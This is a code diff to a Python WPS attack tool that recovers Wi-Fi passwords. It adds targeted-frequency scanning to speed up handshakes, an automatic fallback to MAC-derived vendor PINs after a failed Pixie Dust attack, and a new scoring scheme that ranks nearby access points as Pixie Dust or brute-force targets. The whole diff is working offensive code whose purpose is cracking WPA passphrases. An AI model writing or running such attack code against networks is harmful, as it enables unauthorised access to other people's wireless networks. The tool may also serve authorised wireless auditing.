@@ -1281,11 +1281,14 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
         r = reset if _USE_COLOR else ''
         print(f'\n{info} [{c}AUTO {n}/{STAGES}{r}] {label}')
 
+    _freq = getattr(args, '_freq_mhz', 0) or 0
+
     # ── Stage 1: Pixie Dust ───────────────────────────────────────────────
     _stage(1, 'Pixie Dust attack...')
     result = companion.single_connection(
         bssid=bssid, ssid=ssid, pixiemode=True,
-        showpixiecmd=pxcmd, pixieforce=pxforce, output_file=out_file)
+        showpixiecmd=pxcmd, pixieforce=pxforce, output_file=out_file,
+        freq_mhz=_freq)
     if result and isinstance(result, dict):
         return True
 
@@ -1296,7 +1299,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
         for p in ssid_hints:
             result = companion.single_connection(
                 bssid=bssid, ssid=ssid, pin=p, pixiemode=False,
-                output_file=out_file)
+                output_file=out_file, freq_mhz=_freq)
             if result and isinstance(result, dict):
                 return True
             if delay:
@@ -1313,7 +1316,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
         seen.add(p)
         result = companion.single_connection(
             bssid=bssid, ssid=ssid, pin=p, pixiemode=False,
-            output_file=out_file)
+            output_file=out_file, freq_mhz=_freq)
         if result and isinstance(result, dict):
             return True
         if delay:
@@ -3191,7 +3194,8 @@ class ConnectionStatus:
 
     __slots__ = ('status', 'last_m_message', 'bssid', 'essid',
                  'wpa_psk', 'wps_locked', 'lock_wait', 'm_message_time',
-                 'attempt_start_time', 'auth_failures')
+                 'attempt_start_time', 'auth_failures',
+                 '_last_printed', '_scan_cycles')
 
     def __init__(self):
         self.status            = ''
@@ -3204,6 +3208,8 @@ class ConnectionStatus:
         self.m_message_time    = 0.0   # wall-clock time of last M-message receipt
         self.attempt_start_time= 0.0   # wall-clock time this attempt began
         self.auth_failures     = 0     # consecutive authentication failures
+        self._last_printed     = ''    # dedup: last message category printed
+        self._scan_cycles      = 0     # count of scan→assoc→assoc'd cycles this attempt
 
     def isFirstHalfValid(self) -> bool:
         return self.last_m_message > 5
@@ -3878,7 +3884,7 @@ class Companion:
             return '12345670'
 
     def __wps_connection(self, bssid=None, pin=None, pixiemode=False, pbc_mode=False,
-                         verbose=None):
+                         verbose=None, freq_mhz=None):
         self.connection_status.clear()
         self.pixie_creds.clear()
 
@@ -3890,6 +3896,20 @@ class Companion:
             line = self.wpas.stdout.readline()
             if not line:
                 break
+
+        # ── Frequency-targeted pre-scan ─────────────────────────────────
+        # Telling wpa_supplicant to scan only the AP's exact frequency means
+        # it finds the AP in one scan cycle instead of sweeping all channels.
+        # This cuts the scan→associate→EAPOL delay from ~6 cycles to ~1.
+        if freq_mhz and not pbc_mode:
+            self.sendOnly(f'SCAN freq={freq_mhz}')
+            time.sleep(0.6)   # give the targeted scan time to complete
+            # drain any output produced by the background scan
+            while True:
+                ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.1)
+                if not ready:
+                    break
+                self.wpas.stdout.readline()
 
         if pbc_mode:
             if bssid:
@@ -3931,7 +3951,7 @@ class Companion:
 
     def single_connection(self, bssid=None, ssid=None, pin=None, pixiemode=False,
                           pbc_mode=False, showpixiecmd=False, pixieforce=False,
-                          store_pin_on_fail=False, output_file=None):
+                          store_pin_on_fail=False, output_file=None, freq_mhz=None):
         if not pin:
             if pixiemode:
                 try:
@@ -3956,6 +3976,8 @@ class Companion:
             print(f'{info} Target: {bssid}{vstr}')
             if ssid:
                 print(f'{info} SSID  : {ssid}')
+            if freq_mhz:
+                print(f'{info} Freq  : {freq_mhz} MHz (targeted scan enabled)')
 
         if pixiemode and not pbc_mode:
             pxps_ver = _check_pixiewps()
@@ -3966,18 +3988,18 @@ class Companion:
             print(f'{info} Using: {pxps_ver}')
 
         if pbc_mode:
-            self.__wps_connection(bssid, pbc_mode=pbc_mode)
+            self.__wps_connection(bssid, pbc_mode=pbc_mode, freq_mhz=freq_mhz)
             bssid = self.connection_status.bssid
             pin   = '<PBC mode>'
         elif store_pin_on_fail:
             try:
-                self.__wps_connection(bssid, pin, pixiemode)
+                self.__wps_connection(bssid, pin, pixiemode, freq_mhz=freq_mhz)
             except KeyboardInterrupt:
                 print("\nAborting...")
                 self.__savePin(bssid, pin)
                 return False
         else:
-            self.__wps_connection(bssid, pin, pixiemode)
+            self.__wps_connection(bssid, pin, pixiemode, freq_mhz=freq_mhz)
 
         if self.connection_status.status == 'GOT_PSK':
             self.__credentialPrint(pin, self.connection_status.wpa_psk,
@@ -4005,9 +4027,32 @@ class Companion:
                 pixiedust_pin = self.__runPixiewps(showpixiecmd, pixieforce)
                 if pixiedust_pin:
                     return self.single_connection(bssid, pin=pixiedust_pin, pixiemode=False,
-                                                  store_pin_on_fail=True, output_file=output_file)
+                                                  store_pin_on_fail=True, output_file=output_file,
+                                                  freq_mhz=freq_mhz)
+                # ── Smart auto-fallback after Pixie Dust fails ───────────
+                # Try all vendor-specific PIN algorithms (derived from MAC)
+                # before giving up.  These are fast single-attempt checks.
                 print(f'{warn} Pixie Dust failed -- AP may not be vulnerable or nonce expired.')
-                print(f'{info} Re-run with -K to collect a fresh handshake.')
+                specific_pins = []
+                try:
+                    from_gen = self.generator.getAll(bssid) or []
+                    for item in from_gen:
+                        p = str(item.get('pin', ''))
+                        if p and p not in ('12345670', '00000000') and len(p) in (7, 8):
+                            specific_pins.append((p, item.get('name', '?')))
+                except Exception:
+                    pass
+                if specific_pins:
+                    print(f'{info} Falling back to {len(specific_pins)} vendor-specific PIN(s)...')
+                    for sp, sp_name in specific_pins[:12]:   # cap at 12 fast attempts
+                        print(f'{info} Trying vendor PIN [{sp_name}]: {sp}')
+                        result = self.single_connection(bssid, ssid=ssid, pin=sp,
+                                                        pixiemode=False, store_pin_on_fail=False,
+                                                        output_file=output_file, freq_mhz=freq_mhz)
+                        if result:
+                            return result
+                    print(f'{info} All vendor PINs exhausted.')
+                print(f'{info} Re-run with -K to collect a fresh handshake, or -B for full bruteforce.')
                 return False
             else:
                 missing = []
@@ -4420,6 +4465,7 @@ class WiFiScanner:
         self.channel_filter = channel_filter  # int or None
         self.min_rssi       = min_rssi        # dBm: hide weaker networks (long-distance filter)
         self.prefer_close   = prefer_close    # sort by descending signal strength
+        self._freq_cache: Dict[str, int] = {}  # BSSID -> MHz from last scan
 
         reports_fname = os.path.dirname(os.path.realpath(__file__)) + '/reports/stored.csv'
         try:
@@ -4633,9 +4679,12 @@ class WiFiScanner:
         if self.prefer_close:
             networks.sort(key=lambda x: x['Level'], reverse=True)
 
-        return {(i + 1): n for i, n in enumerate(networks)}
+        result = {(i + 1): n for i, n in enumerate(networks)}
+        # Populate freq cache so the attack loop can do targeted scans
+        self._freq_cache = {n['BSSID']: n['Freq'] for n in networks if n.get('Freq')}
+        return result
 
-    def prompt_network(self) -> Tuple[str, str]:
+    def prompt_network(self) -> Tuple[str, str, int]:
         os.system('clear')
         print(_load_banner())
         _print_startup_panel(
@@ -4663,7 +4712,7 @@ class WiFiScanner:
                     return self.prompt_network()
                 elif int(networkNo) in networks:
                     net = networks[int(networkNo)]
-                    return net['BSSID'], net.get('ESSID', '')
+                    return net['BSSID'], net.get('ESSID', ''), net.get('Freq', 0)
                 else:
                     raise IndexError
             except (ValueError, IndexError):
@@ -4763,30 +4812,58 @@ class WiFiScanner:
             generic_only = set(suggested).issubset({'pin24', 'pin28', 'pin32'})
             has_specific = bool(suggested) and not generic_only
             model_vuln   = bool(self.vuln_list and model_str and model_str in self.vuln_list)
+            chipset_hint = _chipset_mode_hint(network['BSSID'])
+            is_wps1      = network['WPS'] and not network['WPS2']
+            unlocked     = not network['WPS locked']
 
-            # ── Vulnerability probability scoring ──────────────────────
-            vuln_score = 0
+            # ── Pixie Dust probability score (0-99) ──────────────────
+            # High only when OUI is a known-vulnerable chipset family
+            # (Ralink/MediaTek=1, Broadcom=2, Realtek=3).  Being in the
+            # vuln model list is a strong secondary signal.  WPS 1.0 is
+            # more likely to have a weak RNG.
+            pd_score = 0
+            if chipset_hint:
+                pd_score += 50   # OUI maps to a known-weak chipset
             if model_vuln:
-                vuln_score += 40
-            if has_specific and not network['WPS2']:
-                vuln_score += 35
-            elif has_specific:
-                vuln_score += 20
+                pd_score += 30   # specific model confirmed in vuln DB
+            if is_wps1:
+                pd_score += 12   # WPS 1.0 → older firmware, weaker RNG
+            if unlocked:
+                pd_score += 7    # can complete handshake to collect nonce
+
+            # ── Brute-force probability score (0-99) ─────────────────
+            # High when a vendor-specific PIN algorithm is known so we
+            # can derive the correct PIN from the MAC directly.
+            bf_score = 0
+            if has_specific:
+                bf_score += 55   # specific PIN computation known for OUI
             if ssid_hints:
-                vuln_score += 15
-            if not network['WPS locked']:
-                vuln_score += 10
-            if network['WPS'] and not network['WPS2']:
-                vuln_score = min(vuln_score + 5, 99)
+                bf_score += 25   # SSID encodes info about the PIN
+            if unlocked:
+                bf_score += 12   # AP accepts PIN attempts
+            if is_wps1:
+                bf_score += 8    # WPS 1.0 → less strict rate-limiting
+
+            # Overall score = best of the two attack paths
+            # All WPS-present, unlocked networks get a minimum of 5
+            vuln_score  = min(max(pd_score, bf_score,
+                                  5 if network['WPS'] and unlocked else 0), 99)
+            attack_type = 'PD' if pd_score >= bf_score else 'BF'
 
             if vuln_score >= 70:
-                vp_str    = colored(f'H{vuln_score:>2}%' if _compact else f'HIGH {vuln_score:>2}%', 'green')
+                vp_str = colored(
+                    f'H{vuln_score:>2}%{attack_type}' if _compact
+                    else f'HIGH{vuln_score:>2}% [{attack_type}]', 'green')
             elif vuln_score >= 35:
-                vp_str    = colored(f'M{vuln_score:>2}%' if _compact else f'MED  {vuln_score:>2}%', 'yellow')
+                vp_str = colored(
+                    f'M{vuln_score:>2}%{attack_type}' if _compact
+                    else f'MED {vuln_score:>2}% [{attack_type}]', 'yellow')
             elif vuln_score > 0:
-                vp_str    = colored(f'L{vuln_score:>2}%' if _compact else f'LOW  {vuln_score:>2}%', 'red')
+                vp_str = colored(
+                    f'L{vuln_score:>2}%{attack_type}' if _compact
+                    else f'LOW {vuln_score:>2}% [{attack_type}]', 'red')
             else:
-                vp_str    = '?  ' if _compact else 'UNKN    '
+                vp_str = '?  ' if _compact else 'UNKN        '
 
             if _compact:
                 # Compact row: fit in ~80 cols — no signal bar, no dist/SNR, no vendor
@@ -4813,7 +4890,7 @@ class WiFiScanner:
                 color_key = 'red'
             elif vuln_score >= 70:
                 color_key = 'green'
-            elif has_specific or vuln_score >= 35:
+            elif vuln_score >= 35:
                 color_key = 'cyan'
 
             if color_key and not _compact:
@@ -6220,8 +6297,9 @@ if __name__ == '__main__':
                         print(f'{info} No BSSID specified -- scanning for WPS networks...')
                     network_info = scanner.prompt_network()
                     if network_info:
-                        args.bssid = network_info[0]
-                        args.ssid  = network_info[1] if len(network_info) > 1 else None
+                        args.bssid     = network_info[0]
+                        args.ssid      = network_info[1] if len(network_info) > 1 else None
+                        args._freq_mhz = network_info[2] if len(network_info) > 2 else 0
                     else:
                         if not args.loop:
                             break
@@ -6333,7 +6411,8 @@ if __name__ == '__main__':
                             pixiemode=args.pixie_dust,
                             showpixiecmd=args.show_pixie_cmd,
                             pixieforce=args.pixie_force,
-                            output_file=getattr(args, 'output', None)
+                            output_file=getattr(args, 'output', None),
+                            freq_mhz=getattr(args, '_freq_mhz', 0) or 0,
                         )
 
                         # -- Post-success reporting --------------------------------
